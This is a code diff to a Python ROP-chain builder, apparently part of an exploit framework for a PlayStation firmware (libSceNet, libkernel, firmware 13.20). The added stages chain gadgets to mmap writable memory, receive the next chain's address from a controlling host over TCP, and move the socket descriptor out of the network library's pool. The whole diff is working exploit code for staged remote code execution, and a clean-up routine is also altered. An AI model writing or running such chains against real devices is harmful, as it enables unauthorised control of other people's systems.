@@ -35,6 +35,82 @@ class RelapseStageMixin:
     def _place_u64(self, r, v):
         return r.place_qw(v)
 
+    def stage_relocate_workarea(self, size=0x20000):
+        """Allocate private RW space and let the host select the next chain.
+
+        This stage executes in the original CHAIN_B. Both the mmap result and
+        the host-selected destination live in the stage's own chain data, so
+        it never writes to the old SCRATCH or CHAIN_A pool addresses.
+        """
+        from rop import LK
+
+        print(f'[relapse] Stage: relocate_workarea (size={size:#x})')
+        r = self._new_rop()
+
+        # Same anonymous mmap flags used by stage_mmap_fd for RW staging.
+        r.align()
+        r.set_r8(0xFFFFFFFF)             # fd = -1
+        r.pop_rdi(0)                      # addr = NULL
+        r.pop_rsi(size)
+        r.pop_rdx(3)                      # PROT_READ | PROT_WRITE
+        r.pop_rcx(0x1002)                 # MAP_PRIVATE | MAP_ANON
+        r.call_lk('mmap')
+        result_store_slot = r.pos() + 8
+        r.pop_rdi(0)
+        r.store()
+
+        send_buf_slot = r.tcp_send(8)
+
+        # Receive one 8-byte destination chosen by the host. The host can
+        # select the old CHAIN_A when mmap fails, allowing normal cleanup.
+        r.align()
+        fd_copy_dst = r.pos() + 8
+        r.pop_rdi(0)
+        r.pop_rsi(self.CONN_FD_LOC)
+        r.pop_rdx(8)
+        r.call_n(N_PLT_MEMCPY)
+
+        r.align()
+        r.set_r8(0)
+        r.pop_rax(0x1D)                   # recvfrom
+        selected_fd_slot = r.target()
+        r.pop_rdi(0)
+        selected_buf_slot = r.pos() + 8
+        r.pop_rsi(0)
+        r.pop_rdx(8)
+        r.pop_rcx(0x40)                   # MSG_WAITALL
+        r.qw(r.LK_base + LK['clean_syscall'])
+        r.set(fd_copy_dst, r.addr(selected_fd_slot))
+
+        source_slots = r.reload_loop_selected(
+            size=self.RELOAD_SIZE, conn_fd_loc=self.CONN_FD_LOC)
+
+        # These slots follow the terminal reload sequence; they are data only.
+        result_data = r.zeros(8)
+        selected_data = r.zeros(8)
+        r.set(result_store_slot, r.addr(result_data))
+        r.set(send_buf_slot, r.addr(result_data))
+        r.set(selected_buf_slot, r.addr(selected_data))
+        for slot in source_slots:
+            r.set(slot, r.addr(selected_data))
+        return r.build(auto_ending=False)
+
+    def stage_copy_conn_fd(self, new_fd_loc):
+        """Move the accepted TCP fd out of libSceNet's pool, then ACK it."""
+        print(f'[relapse] Stage: copy_conn_fd (dest={new_fd_loc:#x})')
+        r = self._new_rop()
+        r.align()
+        r.pop_rdi(new_fd_loc)
+        r.pop_rsi(self.CONN_FD_LOC)
+        r.pop_rdx(8)
+        r.call_n(N_PLT_MEMCPY)
+
+        send_buf_slot = r.tcp_send(8)
+        r.set(send_buf_slot, new_fd_loc)
+        r.reload_loop(self._reload_dest(), size=self.RELOAD_SIZE,
+                      conn_fd_loc=self.CONN_FD_LOC)
+        return r.build(auto_ending=False)
+
     def _place_mib(self, r, mib):
         data = b''.join(struct.pack('<i', m) for m in mib)
         return r.place(data)
@@ -1087,7 +1163,7 @@ class RelapseStageMixin:
         return r.build(auto_ending=False)
 
     def stage_done(self, msg='RELAPSE DONE', halt=False):
-        """Send notification + TCP ack, close TCP, repair state.
+        """Send notification + TCP ack, close TCP, then park or exit.
         halt=False: exit thread cleanly (frees thread back to system).
         halt=True:  park thread forever (safer if exit crashes)."""
         from rop import LC_LOAD_RDI
@@ -1115,7 +1191,10 @@ class RelapseStageMixin:
         r.call_lk('close')
 
         if halt:
-            r.repair_net_state()
+            # Bootstrap already repaired this shared state on 13.20. A second
+            # repair can clear data recreated while Relapse was running.
+            if self.fw != '13.20':
+                r.repair_net_state()
             r.halt()
         else:
             r.exit_thread_clean()
